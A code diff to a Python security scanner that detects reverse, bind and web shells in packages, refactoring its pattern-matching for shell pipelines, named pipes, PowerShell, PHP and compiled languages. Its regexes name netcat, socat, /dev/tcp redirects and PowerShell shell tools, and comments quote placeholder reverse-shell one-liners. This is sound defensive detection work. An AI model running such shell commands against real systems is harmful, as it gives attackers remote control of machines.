@@ -8,10 +8,13 @@ from __future__ import annotations
 
 import base64
 import binascii
+import bisect
+import functools
 import itertools
 import re
-from collections.abc import Iterator
+from collections.abc import Iterable, Iterator, Mapping
 from dataclasses import dataclass
+from types import MappingProxyType
 from typing import Any
 
 from spellwarden_scan.package import Package
@@ -27,16 +30,21 @@ class Hit:
     path: str
     line: int
     text: str
-    kind: str  # `reverse`, `bind` or `web`
+    kind: str  # `reverse`, `bind` or `web`; `method` and `methods` for a method of a page; `unread`
     host: str
     document: bool
     severity: str = ""
 
 
+def _worst(hosts: Iterable[str]) -> str:
+    """Of the hosts a program connects to, the one that is worst to give a shell to: a real one, then one left open."""
+    order = (at.LOCAL, at.OPEN, at.REAL)
+    return max(hosts, key=lambda host: order.index(at.address(host)), default="")
+
+
 _DEV = re.compile(r"/dev/(?:tcp|udp)/([^/\s\"';|&)]+)/([^\s\"';|&)>]+)")
 _DEV_SHELL = re.compile(r"(?:^|[\s;&|(\"'`/])(?:ba|z|da|k|a|c)?sh\s+(?:-\w+\s+)*[<>&\d\s]*(?:&>|>&|>|<>|<|&>>)\s*/dev/(?:tcp|udp)/([^/\s\"';|&)]+)/([^\s\"';|&)>]+)")
 _COMMENT = re.compile(r"^\s*(?:#|//|--|;)")
-_CLIENTS = frozenset({"nc", "ncat", "netcat", "nc.traditional", "nc.openbsd", "nc64", "telnet", "openssl", "socat"})
 _NETCAT = frozenset({"nc", "ncat", "netcat", "nc.traditional", "nc.openbsd", "nc64", "nc32"})
 _NETCAT_VALUES = "pswqiXxoOgGTVIPmWM"
 _INTERPRETER = re.compile(r"(?:^|[\\/])?(?:(?:ba|z|da|k|a|c|tc|fi|rba)?sh|cmd|powershell|pwsh|python[\d.]*|perl)(?:\.exe)?$", re.IGNORECASE)
@@ -126,10 +134,14 @@ def _shell_hits(step: at.Step) -> Iterator[tuple[str, str]]:
     if name in ("gs-netcat", "gs-mount") and any(re.fullmatch(r"-\w*l\w*", word) for word in step.words):
         yield "reverse", ""
         return
-    if step.redirects and name in at.SHELLS and "ztcp" in step.place.text and any("REPLY" in target for _d, _o, target in step.redirects):
-        found = re.search(r"\bztcp\s+(-l\s+)?(?:-\w+\s+)*([\w.$-]+)", step.place.text)
-        if found is not None:
-            yield ("bind" if found.group(1) else "reverse"), found.group(2)
+    if step.redirects and name in at.SHELLS and any("REPLY" in target for _d, _o, target in step.redirects):
+        facts = step.place.facts
+        if "ztcp" not in facts:
+            called = [("bind" if found.group(1) else "reverse", found.group(2)) for found in re.finditer(r"\bztcp\s+(-l\s+)?(?:-\w+\s+)*([\w.$-]+)", step.place.text)]
+            worst = _worst(host for _kind, host in called)
+            facts["ztcp"] = next((each for each in called if each[1] == worst), None)
+        if facts["ztcp"] is not None:
+            yield facts["ztcp"]
             return
     if name == "powercat" or name.startswith("invoke-powershelltcp"):
         text = " ".join(step.words)
@@ -143,80 +155,95 @@ def _shell_hits(step: at.Step) -> Iterator[tuple[str, str]]:
         if name in at.SHELLS or name in ("script", "su", "login"):
             yield "reverse", dev.group(1)
             return
-        if any(_reads_input(other) for other in step.pipe()) and "<" in operator:
+        if "<" in operator and (_piped(step.pipeline).reads if step.pipeline is not None else _reads_input(step)):
             yield "reverse", dev.group(1)
             return
         if name in ("exec", ""):
             if _descriptor_used(step, _descriptor or "0"):
                 yield "reverse", dev.group(1)
                 return
-    pipe = step.pipe()
-    if len(pipe) > 1 and _reads_input(step):
-        for other in pipe:
-            client = _client(other)
-            if client is not None and (other.stage < step.stage or _loops(pipe) or any(
-                    p.name in ("cat", "tail") for p in pipe[:step.stage])):
-                yield ("bind" if client[0] else "reverse"), client[1]
-                return
+    dev = _DEV.search(step.group) if step.group else None  # `{ sh; } >& /dev/tcp/H/P 0>&1`
+    if dev is not None and _reads_input(step):
+        yield "reverse", dev.group(1)
+        return
+    if step.pipeline is not None and _reads_input(step):
+        piped = _piped(step.pipeline)
+        if piped.client is not None and (piped.first < step.stage or piped.copied < step.stage or step.pipeline.writes):
+            yield piped.client
+            return
     if name in at.SHELLS and step.redirects:  # `nc H P < f | tee ... ; sh < f > f2`: one shell over named pipes
         yield from _over_fifo(step)
 
 
-def _loops(pipe: list[at.Step]) -> bool:
-    return any(">" in operator and not target.isdigit() for stage in pipe for _d, operator, target in stage.redirects)
+@dataclass(frozen=True)
+class _Piped:
+    reads: bool  # a shell in the pipe runs what it is sent
+    client: tuple[str, str] | None  # `(kind, host)` of the connection in it
+    first: int  # its stage
+    copied: int  # the first stage that hands a file on (`cat fifo`)
+
+
+def _piped(pipe: at.Pipe) -> _Piped:
+    held = pipe.facts.get("shell")
+    if held is None:
+        clients = [(step.stage, *client) for step in pipe.steps if (client := _client(step)) is not None]
+        worst = _worst(host for _stage, _listens, host in clients)
+        client = next((("bind" if listens else "reverse", host) for _stage, listens, host in clients if host == worst), None)
+        held = pipe.facts["shell"] = _Piped(any(_reads_input(step) for step in pipe.steps), client, clients[0][0] if clients else 0,
+                                            next((step.stage for step in pipe.steps if step.name in ("cat", "tail")), len(pipe.steps)))
+    return held
+
+
+_FIFO_CLIENT = re.compile(r"\b(?:nc|ncat|netcat|telnet)\b((?:\s+-\S+)*)\s+([\w.$<>{}-]+)")
 
 
 def _over_fifo(step: at.Step) -> Iterator[tuple[str, str]]:
-    root = step.place.text
-    if "mkfifo" not in root and "mknod" not in root:
-        return
-    inputs = {target for _d, operator, target in step.redirects if operator == "<"}
-    fifos = set(re.findall(r"(?:mkfifo|mknod)\s+(?:-\S+\s+)*([^\s;&|]+)", root))
-    if not inputs & fifos:
-        return
-    for line in root.split("\n"):
-        found = re.search(r"\b(?:nc|ncat|netcat|telnet)\b((?:\s+-\S+)*)\s+([\w.$<>{}-]+)", line)
-        if found is not None and any(fifo in line for fifo in fifos):
-            yield ("bind" if "l" in found.group(1) else "reverse"), found.group(2)
+    facts = step.place.facts
+    if "fifo" not in facts:
+        held: dict[str, tuple[str, str]] = {}  # a named pipe -> the connection that works on it
+        fifos = {name.strip("\"'") for name in re.findall(r"(?:mkfifo|mknod)\s+(?:-\S+\s+)*([^\s;&|]+)", step.place.text)}
+        for line in step.place.rows if fifos else ():
+            found = _FIFO_CLIENT.search(line)
+            if found is not None and (used := fifos & set(re.split(r"[\s<>|;&\"'()]+", line))):
+                given = "bind" if "l" in found.group(1) else "reverse", found.group(2)
+                for name in used:
+                    if name not in held or _worst((held[name][1], given[1])) != held[name][1]:
+                        held[name] = given
+        facts["fifo"] = held
+    for _descriptor, operator, target in step.redirects:
+        if operator == "<" and target in facts["fifo"]:
+            yield facts["fifo"][target]
             return
+
+
+_READS_FROM = re.compile(r"<&\s*(\d+)\b|-u\s*(\d+)\b")
+_SHELL_ON = re.compile(r"(?:ba|z|da|k)?sh\b([^\n;|]{0,300})")
+_RUNS_READ = re.compile(r"\beval\b|\|\s*(?:/bin/)?(?:ba|z|da|k)?sh\b|(?:do|;|\(|\{)\s*\"?\$\{?\w+\}?\"?\s*(?:[\d&]*>|\||;|\))|(?:ba|z|da|k)?sh\s+-c\s+\"?\$")
 
 
 def _descriptor_used(step: at.Step, descriptor: str) -> bool:
     """Whether a shell, `eval` or a command that is a variable works on descriptor N after `exec N<>/dev/tcp/...`."""
-    text = step.place.text
-    after = text[text.find("/dev/tcp/") if "/dev/tcp/" in text else text.find("/dev/udp/"):]
-    if descriptor in ("0", "1"):
-        return re.search(r"(?:^|[;&\n]\s*|\s)(?:exec\s+)?(?:/bin/)?(?:ba|z|da|k)?sh\b(?!\s+[\w./])", after) is not None
-    reads = re.search(rf"<&\s*{re.escape(descriptor)}\b|-u\s*{re.escape(descriptor)}\b", after)
-    runs = re.search(rf"(?:ba|z|da|k)?sh\b[^\n;|]*(?:<|>)&\s*{re.escape(descriptor)}\b|\beval\b|\|\s*(?:/bin/)?(?:ba|z|da|k)?sh\b|"
-                     rf"(?:do|;|\(|\{{)\s*\"?\$\{{?\w+\}}?\"?\s*(?:[\d&]*>|\||;|\))|(?:ba|z|da|k)?sh\s+-c\s+\"?\$", after)
-    return reads is not None and runs is not None
+    facts = step.place.facts
+    if "descriptors" not in facts:
+        text = step.place.text
+        after = text[text.find("/dev/tcp/") if "/dev/tcp/" in text else text.find("/dev/udp/"):]
+        reads = {one or other for one, other in _READS_FROM.findall(after)}
+        runs = reads if _RUNS_READ.search(after) else {number for found in _SHELL_ON.finditer(after) for number in re.findall(r"[<>]&\s*(\d+)\b", found.group(1))} & reads
+        own = re.search(r"(?:^|[;&\n]\s*|\s)(?:exec\s+)?(?:/bin/)?(?:ba|z|da|k)?sh\b(?!\s+[\w./])", after) is not None
+        facts["descriptors"] = runs | {"0", "1"} if own else runs - {"0", "1"}
+    return descriptor in facts["descriptors"]
 
 
 # --- programs given on the command line, and programs in other languages ---------------------------------------------------------
 
-_INLINE = {"python": ("-c", "python"), "perl": ("-e", "perl"), "ruby": ("-e", "ruby"), "php": ("-r", "php"), "lua": ("-e", "lua"),
-           "node": ("-e", "javascript"), "nodejs": ("-e", "javascript"), "bun": ("-e", "javascript")}
-
-
 def _inline(step: at.Step) -> tuple[str, str] | None:
-    """`(language, program)` of an interpreter that is given its program as a word, or on its standard input."""
-    name = re.sub(r"[\d.]+$", "", step.name)
-    if name in ("awk", "gawk", "mawk"):
+    """`(language, program)` of an AWK or PowerShell program given as a word; the other languages are places of their own."""
+    if step.name in ("awk", "gawk", "mawk"):
         return "awk", max(step.words, key=len, default="")
-    if name in ("powershell", "pwsh"):
+    if step.name in ("powershell", "pwsh"):
         return "powershell", _powershell_words(step.words)
-    if name == "iex" or name == "invoke-expression":
+    if step.name in ("iex", "invoke-expression"):
         return "powershell", "iex " + " ".join(step.words)
-    held = _INLINE.get(name)
-    if held is None:
-        return None
-    flag, lang = held
-    for index, word in enumerate(step.words[:-1]):
-        if word in ("--eval", "--print") or re.fullmatch(rf"-\w*{flag[1]}", word):
-            return lang, " ".join(step.words[:index] + step.words[index + 1:]) if lang in ("perl", "ruby") else step.words[index + 1]
-    if step.fed:
-        return lang, step.fed
     return None
 
 
@@ -227,10 +254,11 @@ def _powershell_words(words: list[str]) -> str:
     return " ".join(words)
 
 
-_PS_CONNECT = re.compile(r"(?i)Sockets\.TCPClient\s*\(?\s*[\"']?([^\"',)\s]*)|Sockets\.TCPClient\b.*?\.Connect\w*\s*\(\s*[\"']?([^\"',)\s]*)", re.DOTALL)
+_PS_CONNECT = re.compile(r"(?i)Sockets\.TCPClient\b\s*\(?\s*[\"']?([^\"',)\s;]*)")
+_PS_LATER = re.compile(r"(?i)\.Connect\w*\s*\(\s*[\"']?([^\"',)\s]*)")
 _PS_RUN = re.compile(r"(?i)\biex\b|Invoke-Expression|ScriptBlock\]?::Create|\[PowerShell\]::Create|RedirectStandardInput|\|\s*(?:cmd|powershell)(?:\.exe)?\b")
-_PS_STREAM = re.compile(r"(?i)GetStream|StreamWriter|StreamReader|\.Read\(|\.Receive\(")
-_PS_TOOL = re.compile(r"(?i)Invoke-PowerShellTcp\w*\b[^\n;]*?-(?:Reverse|Bind)|\bpowercat\b[^\n;]*\s-e[p]?\b")
+_PS_STREAM = re.compile(r"(?i)GetStream|NetworkStream|\.Receive\(")
+_PS_TOOL = re.compile(r"(?i)Invoke-PowerShellTcp\w*\b[^\n;]{0,400}?-(?:Reverse|Bind)|\bpowercat\b(?:(?!\bpowercat\b)[^\n;]){0,400}\s-ep?\b")
 _PS_HOST = re.compile(r"(?i)-(?:IPAddress|c)\s+[\"']?([^\s\"']+)")
 
 
@@ -244,23 +272,37 @@ def _decoded(text: str) -> str:
         return ""
 
 
+def _ps_hosts(text: str) -> list[str]:
+    """The hosts a PowerShell text connects to; those whose stream it takes, when it says so by the client's name."""
+    hosts, taken = [], []
+    streams = {name.lower() for name in re.findall(r"(?i)\$(\w+)\.(?:GetStream|Client)\b", text)}
+    found = list(_PS_CONNECT.finditer(text))
+    later = [match for match in _PS_LATER.finditer(text)] if any(not match.group(1) or match.group(1)[0] in "-)" for match in found) else []
+    for match in found:
+        host = _named(match.group(1), text)
+        named = re.search(r"\$(\w+)\s*=[^=;\n]{0,80}$", text[max(0, match.start() - 120):match.start()])
+        hosts.append(host)
+        if named is not None and named.group(1).lower() in streams:
+            taken.append(host)
+    if later:
+        held = [_named(match.group(1), text) for match in later[:50]]
+        hosts, taken = [host for host in hosts if host] + held, [host for host in taken if host] + held
+    return taken or hosts
+
+
 def _powershell(text: str) -> Iterator[tuple[str, str]]:
     for encoded in _PS_ENCODED.finditer(text):  # a program nobody can read that opens a connection of its own
         inner = _decoded(encoded.group(1))
-        found = _PS_CONNECT.search(inner)
-        if found is not None:
-            yield "reverse", _named(next((g for g in found.groups() if g), ""), inner)
+        if _PS_CONNECT.search(inner) is not None:
+            yield "reverse", _worst(_ps_hosts(inner))
             return
-    tool = _PS_TOOL.search(text)
-    if tool is not None:
+    for tool in itertools.islice(_PS_TOOL.finditer(text), 50):
         host = _PS_HOST.search(tool.group() + text[tool.end():tool.end() + 200])
         bound = re.search(r"(?i)-Bind\b|\s-l\b", tool.group()) is not None
         yield ("bind" if bound else "reverse"), host.group(1) if host else ""
-        return
     if _PS_RUN.search(text) and _PS_STREAM.search(text):
-        found = _PS_CONNECT.search(text)
-        if found is not None:
-            yield "reverse", _named(next((g for g in found.groups() if g), ""), text)
+        if _PS_CONNECT.search(text) is not None:
+            yield "reverse", _worst(_ps_hosts(text))
         elif re.search(r"(?i)Sockets\.TcpListener", text) and not re.search(r"(?i)TcpListener\S*\s*\(?\s*(?:\[[\w.]*IPAddress\]::Loopback|[\"']127\.)", text):
             yield "bind", ""
 
@@ -270,49 +312,145 @@ def _named(value: str, text: str) -> str:
     value = value.strip().strip("\"'")
     name = value.lstrip("$@")
     if value and re.fullmatch(r"[$@]?[A-Za-z_]\w*", value):
-        found = re.search(rf"(?<!\w)[$@]?{re.escape(name)}(?:\s*:\s*\w+)?\s*:?=\s*[\"']([^\"'\n]+)[\"']", text)
-        if found is not None:
-            return found.group(1)
+        return _texts_of(text).get(name, value)
     return value
+
+
+@functools.lru_cache(maxsize=2)
+def _texts_of(text: str) -> dict[str, str]:
+    """The first text each name of a program is given."""
+    held: dict[str, str] = {}
+    for found in re.finditer(r"(?<!\w)[$@]?(\w+)(?:\s*:\s*\w+)?\s*:?=\s*[\"']([^\"'\n]+)[\"']", text):
+        held.setdefault(found.group(1), found.group(2))
+    return held
 
 
 @dataclass(frozen=True)
 class _Language:
     connect: re.Pattern
     run: re.Pattern
-    join: re.Pattern | None = None  # what ties the two together, where naming both is common in honest programs
+    ends: str = r"[;\n]"  # what ends a statement
 
 
 _SH = r"[\"'`](?:/bin/|/usr/bin/|/system/bin/)?(?:ba|z|da|k|a)?sh\b|[\"'`]cmd(?:\.exe)?\b|[\"'`]powershell"
+_ANY_SHELL = re.compile(rf"{_SH}|/bin/(?:ba|z|da|k|a)?sh\b|cmd\.exe|powershell|ComSpec|\bSHELL\b", re.IGNORECASE)
 _LANGUAGES = {
     "perl": _Language(re.compile(r"\baccept\s*\(|PeerAddr\s*(?:=>|,)\s*([^,)\s]+)|\bconnect\s*\(|IO::Socket::INET\S*\s*\(?\s*(?:[\"']([^\"':]+))?"),
-                      re.compile(r"(?:exec|system)\s*[({]?\s*(?:\{?\s*)?(?:[\"'`]|q[qx]?.)(?:/bin/)?(?:ba|z|da|k)?sh|`\$_`|system\s*\$_|qx|exec\s*\$|`\$\w+`"),
-                      re.compile(r"open\s*\(?\s*STD(?:IN|OUT)|fdopen|STDIN->|while\s*\(?\s*<|print\s+\$?\w+\s+`")),
-    "ruby": _Language(re.compile(r"TCPServer\.(?:new|open)|TCPSocket\.(?:new|open)\s*\(?\s*([^,)\s]+)"),
-                      re.compile(rf"\bexec\b|IO\.popen|\bspawn\b|%x|`#?\{{?|{_SH}|Open3"), re.compile(r"gets|<&|\.read|to_i|:in\s*=>|reopen")),
-    "lua": _Language(re.compile(r":connect\s*\(\s*([^,)]+)|socket\.connect\s*\(\s*([^,)]+)"), re.compile(r"os\.execute|io\.popen"),
-                     re.compile(r":receive|<&|/dev/tcp")),
-    "go": _Language(re.compile(r"net\.Dial(?:Timeout|TCP)?\s*\(\s*\"\w+\"\s*,\s*([^,)]+)|tls\.Dial\s*\(\s*\"\w+\"\s*,\s*([^,)]+)|net\.Listen\s*\("),
-                    re.compile(r"exec\.Command\w*\("), re.compile(r"\.Std(?:in|out)\s*(?:,\s*\w+\.Std\w+\s*)*=\s*\w*(?:conn|sock|c)\w*\b|io\.Copy\(\s*\w*(?:conn|c)\w*\s*,|"
-                                                                r"exec\.Command\w*\([^)]*(?:message|msg|cmd|command|line|string\(buf)")),
-    "c": _Language(re.compile(r"\bconnect\s*\(|WSAConnect\s*\(|\baccept\s*\("), re.compile(r"\bexec[lv][pe]*\s*\(|CreateProcess\w*\s*\(|\bsystem\s*\(\s*\w+\s*\)"),
-                   re.compile(r"\bdup2\s*\(\s*\w*(?:sock|s|fd|client|conn)\w*\s*,\s*[012i]|hStd(?:Input|Output)\s*=\s*\(HANDLE\)|std::\w*in\b")),
-    "rust": _Language(re.compile(r"TcpStream::connect\s*\(\s*([^)]+)"), re.compile(rf"Command::new\s*\(\s*(?:{_SH})"), re.compile(r"from_raw_fd|into_raw_fd|\.stdin\(")),
-    "java": _Language(re.compile(r"new\s+(?:java\.net\.)?Socket\s*\(\s*([^,)]+)"), re.compile(r"ProcessBuilder|getRuntime\s*\(\s*\)|\.execute\(\)"),
-                      re.compile(r"getInputStream")),
-    "csharp": _Language(re.compile(r"new\s+(?:System\.Net\.Sockets\.)?TcpClient\s*\(\s*([^,)]+)"), re.compile(r"new\s+(?:System\.Diagnostics\.)?Process\b|Process\.Start|cmd\.exe"),
-                        re.compile(r"GetStream")),
-    "nim": _Language(re.compile(r"\.connect\s*\(\s*([^,)]+)"), re.compile(r"execProcess|execCmd"), re.compile(r"recvLine|recv")),
-    "swift": _Language(re.compile(r"\bconnect\s*\("), re.compile(r"Process\(\)|execv"), re.compile(r"dup2")),
-    "vbs": _Language(re.compile(r"(?i)MSWinsock\.Winsock"), re.compile(r"(?i)\.Exec\b|\.Run\b"), None),
+                      re.compile(r"\b(?:exec|system|qx|popen)\b|`|open\s*\(?[^;]{0,60}\|"), r";"),
+    "ruby": _Language(re.compile(r"TCPServer\.(?:new|open)\s*\(?\s*([^,)\s]+)|TCPSocket\.(?:new|open)\s*\(?\s*([^,)\s]+)"),
+                      re.compile(r"\bexec\b|IO\.popen|\bspawn\b|\bsystem\b|%x|`|\bOpen3\b|\beval\b")),
+    "lua": _Language(re.compile(r":connect\s*\(\s*([^,)]+)|socket\.connect\s*\(\s*([^,)]+)"), re.compile(r"os\.execute|io\.popen|\bload(?:string)?\b")),
+    "go": _Language(re.compile(r"net\.Dial(?:Timeout|TCP)?\s*\(\s*\"(?!unix)\w+\"\s*,\s*([^,)]+)|tls\.Dial\s*\(\s*\"\w+\"\s*,\s*([^,)]+)|net\.Listen\s*\(\s*(?:\"(?!unix)\w+\"|\w+)\s*,\s*([^,)]+)"),
+                    re.compile(r"exec\.Command\w*\(")),
+    "c": _Language(re.compile(r"\bconnect\s*\(|WSAConnect\s*\(|\baccept\s*\("), re.compile(r"\bexec[lv][pe]*\s*\(|CreateProcess\w*\s*\(|\bsystem\s*\(|\b_?popen\s*\("), r"[;{}]"),
+    "rust": _Language(re.compile(r"TcpStream::connect\s*\(\s*([^)]+)|TcpListener::bind\s*\(\s*([^)]+)"), re.compile(r"Command::new\s*\("), r";"),
+    "java": _Language(re.compile(r"new\s+(?:java\.net\.)?Socket\s*\(\s*([^,)]+)"), re.compile(r"ProcessBuilder\s*\(|\.exec\s*\(|\.execute\s*\("), r"[;{}]"),
+    "csharp": _Language(re.compile(r"new\s+(?:System\.Net\.Sockets\.)?TcpClient\s*\(\s*([^,)]+)"), re.compile(r"new\s+(?:System\.Diagnostics\.)?Process(?:StartInfo)?\b|Process\.Start|\.Arguments\s*="), r"[;{}]"),
+    "nim": _Language(re.compile(r"\.connect\s*\(\s*([^,)]+)"), re.compile(r"\bexec(?:Process|Cmd|CmdEx|ShellCmd)\b|startProcess")),
+    "swift": _Language(re.compile(r"\bconnect\s*\("), re.compile(r"Process\(\)|\bexecv\w*\s*\(|\bposix_spawn")),
 }
+# --- what ties a command to a connection in a program no syntax tree is made of ---
+_GIVES = re.compile(r"([\w$@%.*]+(?:\s*,\s*[\w$@%.*]+){0,4})\s*\)?\s*(?::=|<-|(?<![=!<>])=(?![=~>]))\s*(?=([^;\n]{1,300}))")
+_FILLS = re.compile(r"(?:(\w+)\s*(?:->|\.|::|:)\s*)?\w*(?:[rR]ead|[rR]ecv|[rR]eceive|fgets)\w*\s*\(([^()]{0,120})\)")
+_ADDS = re.compile(r"(\w+)\s*\.\s*(?:[aA]ppend|add|push|push_str|extend|concat)\w*\s*\((.{0,120})")
+_TYPED = re.compile(r"\b(\w+)\s+\*?net\.Conn\b|\b(\w+)\s*:\s*&?\s*(?:mut\s+)?TcpStream\b|\b(?:Socket|TcpClient|NetworkStream)\s+(\w+)\s*[,)]")
+_INPUT_OF = re.compile(r"\.getOutputStream\b|\.StandardInput\b|StdinPipe\b|\.stdin\b|\.outputStream\b|\.inputStream\b(?=.*[eE]xec)")
+_STANDARD = re.compile(r"\bSTD(?:IN|OUT)\b|\$std(?:in|out)\b|\.Std(?:in|out)\b|hStd(?:In|Out)put|\.stdin\s*\(|\bdup2\b|fdopen|:in\b|\.StandardInput\b|<&")
+_DIRECT_INPUT = re.compile(r"\b(\w+)\s*(?:\.\s*getOutputStream\b|\.\s*StandardInput\b|\.\s*outputStream\b|\.\s*stdin\b)")
+_NO_NAME = frozenset({"_", "err", "e", "error", "ok", "nil", "null", "new", "my", "local", "let", "var", "const", "int", "char", "string", "true", "false", "self", "this", "sizeof", "NULL", "0", "1", "2", "n", "len"})
+
+
+def _words(text: str) -> set[str]:
+    return set(re.findall(r"\w+", text)) - _NO_NAME
+
+
+def _tied(held: _Language, text: str, connects: list[re.Match]) -> list[re.Match]:
+    """The connections whose data becomes a command, or whose ends are a shell's own input: `conn` in `cmd.Stdin = conn`, `line` in
+    `exec.Command("sh", "-c", line)` after `line = reader.ReadString(...)` after `reader = bufio.NewReader(conn)`. Names are followed
+    as words of the text, so a command that never meets the connection is not tied to it."""
+    gives = [(_words(found.group(1)), _words(re.split(r",\s*\w+\s*=(?!=)", found.group(2))[0]), found.group(2)) for found in _GIVES.finditer(text)]
+    fills = [(found.group(1) or "", _words(found.group(2))) for found in _FILLS.finditer(text)]
+    adds = [(found.group(1), _words(found.group(2))) for found in _ADDS.finditer(text)]
+    typed = {next(filter(None, found.groups())) for found in _TYPED.finditer(text)}
+    shell = _ANY_SHELL.search(text) is not None
+    numbered = shell and re.search(r"(?:[\"'`]|/)(?:ba|z|da|k)?sh\b[^\n]{0,80}<&\s*\d", text) is not None  # a shell on a descriptor by its number
+    if numbered:
+        return connects[:8]
+    pieces = [(piece, words) for whole in re.split(held.ends, text) for piece in re.split(r",(?=\s*\w+\s*=(?!=))", whole)
+              if (words := _words(piece)) and (held.run.search(piece) or _STANDARD.search(piece) or re.search(r"[wW]rite|[pP]rint|[cC]opy|transferTo|puts|<<|new\s+\w+\(", piece))]
+    found = []
+    for connect in connects[:8]:
+        before = text[max(0, connect.start() - 160):connect.start()]
+        named = re.search(r"([\w$]+)(?:\s*,\s*\w+)?\s*(?::\s*\w+\s*)?(?::=|=)\s*[^=;\n]{0,100}$", before)
+        own = re.search(r"(\w+)$", before) if re.match(r"[.:]connect", connect.group()) else None
+        after = text[connect.end():connect.end() + 80]
+        first = re.findall(r"\w+", after.partition(")")[0])[:2 if connect.group().startswith("accept") else 1] if re.fullmatch(r"\w+\s*\(", connect.group()) else []
+        seeds = {name.lstrip("$") for name in ([named.group(1)] if named else []) + ([own.group(1)] if own else []) + first} | typed
+        end = re.search(r"[;\n}]", text[connect.end():connect.end() + 2000])
+        start = max((match.end() for match in re.finditer(r"[;\n{}]", before)), default=0)
+        around = before[start:] + text[connect.start():connect.end() + (end.start() if end else 300)][:2000]
+        if held.run.search(around) and (_STANDARD.search(around) or re.search(r"=>\s*TCPSocket", around)):
+            found.append(connect)
+            continue
+        names, inputs = seeds - _NO_NAME, set()
+        for _round in range(6):
+            size = len(names) + len(inputs)
+            for left, right, raw in gives:
+                if right & names:
+                    names |= left
+                elif _INPUT_OF.search(raw):
+                    inputs |= left
+            for owner, given in fills:
+                if owner in names or given & names:
+                    names |= given
+            names.update(owner for owner, given in adds if given & names)
+            if len(names) + len(inputs) == size:
+                break
+        if any(re.search(rf"while\s*\(?\s*<\s*\$?{re.escape(name)}\s*>", text) for name in itertools.islice(names, 20)):
+            names.add("$_")
+        inputs -= names
+        if any(words & names and (_runs_with(held, piece, names) or shell and (_STANDARD.search(piece) or words & inputs or any(owner not in names for owner in _DIRECT_INPUT.findall(piece)))) or "$_" in names and re.search(r"(?:system|exec|qx|`)\W{0,3}\$_", piece)
+               for piece, words in pieces):
+            found.append(connect)
+    return found
+
+
+# programs that start no other program and read no command, whatever they are given
+_RUNS_NO_OTHER = frozenset({"ls", "cat", "echo", "printf", "ping", "ping6", "traceroute", "nslookup", "dig", "host", "whois", "date", "whoami", "id", "uname", "hostname", "uptime", "df", "du", "ps", "wc", "stat",
+                            "file", "head", "tail", "grep", "cut", "uniq", "kill", "killall", "pkill", "pgrep", "which", "ffmpeg", "ffprobe", "say", "arping", "tr", "basename", "dirname", "sha256sum", "md5sum"})
+_ITS_OWN_PLACE = re.compile(r"\s*[\"'`](?:/(?:usr/(?:local/)?)?bin/|/(?:usr/)?sbin/)?([\w.-]+)[\"'`][\s)]*")
+
+
+def _runs_with(held: _Language, piece: str, names: set[str]) -> bool:
+    """Whether what is run in a statement holds one of the names: `c.puts `ls`` runs a command of the program's own, and so does
+    `exec.Command("ls", name)`, which gives a value to a program that starts no other. Any other program is taken for one that may
+    run what it is given; the program that starts itself again (`os.Args[0]`) is its own."""
+    for run in held.run.finditer(piece):
+        rest = piece[run.end():]
+        given = rest.partition("`")[0] if run.group() == "`" else rest[:400]
+        if run.group().endswith("("):
+            words = given.split(",")
+            program = words[1] if "Context" in run.group() and len(words) > 1 else words[0]
+            literal = _ITS_OWN_PLACE.fullmatch(program)
+            if program.strip(" )") == "os.Args[0]" or literal is not None and literal.group(1) in _RUNS_NO_OTHER:
+                continue
+        if _words(given) & names:
+            return True
+        if run.group() == "`":
+            break
+    return False
+
+
 _AWK = re.compile(r"/inet/(?:tcp|udp)/\d+/([^/\s\"]+)/")
 _FSOCKOPEN = re.compile(r"\b(?:p?fsockopen|stream_socket_client|socket_connect)\s*\(\s*(?:\$\w+\s*,\s*)?[\"']?([^\"',)]+)")
+_PHP_SHELL = re.compile(rf"<&|proc_open\s*\(\s*(?:{_SH}|\$\w*(?:shell|cmd|command)\b)|"
+                        r"(?:shell_exec|system|exec|passthru|popen)\s*\(\s*(?:trim\s*\(\s*)?(?:\$\w*(?:cmd|command|input|line|buf|data)\w*|fgets|fread)")
 _PHP_RUN = re.compile(r"\b(?:proc_open|shell_exec|passthru|popen|pcntl_exec|system|exec)\s*\(|`[^`]*`")
 
 
 _GO_INPUT = r"\w+\.(?:URL\.Query\(\)\.Get|FormValue|PostFormValue|Header\.Get)\([^)]*\)"
 _GO_RUN = r"exec\.Command(?:Context)?\(\s*(?:\w+\s*,\s*)?\"(?:/bin/)?(?:ba|z|da)?sh\"\s*,\s*\"-\w*c\"\s*,\s*"
+_GO_GIVEN = re.compile(r"(?m)([^=\n;]{0,80})(?<![!=<>])=(?!=)\s*([^\n;]{1,100})")  # `network, address := "unix", path`
 _RUBY_INPUT = r"(?:params|request\.(?:params|headers|cookies)|cookies)\s*(?:\[[^\]]+\]|\.fetch\([^)]*\))"
 _RUBY_RUN = r"(?:\b(?:system|exec|spawn|eval|instance_eval|IO\.popen|Open3\.\w+)\s*\(?\s*(?:\"#\{)?|`#\{|%x[\[({]#\{)\s*"
 # what a request sends is the whole command
@@ -329,17 +467,26 @@ def _named_input(lang: str, text: str) -> int | None:
     return None
 
 
-def _foreign(lang: str, text: str) -> Iterator[tuple[str, str, int]]:
+def _metered(matches: Iterable[re.Match], meter: Any, path: str | None, reads: int = 0) -> Iterator[re.Match]:
+    """The matches of a pattern, each counted by the text up to it and by the `reads` characters that are looked at behind it."""
+    last = 0
+    for found in matches:
+        if meter is not None:
+            meter.tick(max(0, found.end() - last) + reads, path)
+        last = found.end()
+        yield found
+
+
+def _foreign(lang: str, text: str, meter: Any = None, path: str | None = None) -> Iterator[tuple[str, str, int]]:
     """`(kind, host, offset)` for a program in a language no syntax tree is made of."""
     if lang == "php":
-        found = _FSOCKOPEN.search(text)
-        if found is not None:
-            run = _PHP_RUN.search(text)
-            if run is not None and re.search(rf"<&|proc_open\s*\(\s*(?:{_SH}|\$\w*(?:shell|cmd|command)\b)|"
-                                             r"(?:shell_exec|system|exec|passthru|popen)\s*\(\s*(?:trim\s*\(\s*)?(?:\$\w*(?:cmd|command|input|line|buf|data)\w*|fgets|fread)", text):
-                yield "reverse", _named(re.sub(r"^\w+://", "", found.group(1)).split(":")[0], text), found.start()
-                return
-        yield from _php_page(text)
+        found = list(itertools.islice(_FSOCKOPEN.finditer(text), 50))
+        if found and _PHP_RUN.search(text) and _PHP_SHELL.search(text):
+            given = [(_named(re.sub(r"^\w+://", "", each.group(1)).split(":")[0], text), each.start()) for each in found]
+            worst = _worst(host for host, _start in given)
+            yield "reverse", worst, next(start for host, start in given if host == worst)
+            return
+        yield from _php_page(text, meter, path)
         return
     if lang in ("jsp", "aspx"):
         yield from _server_page(lang, text)
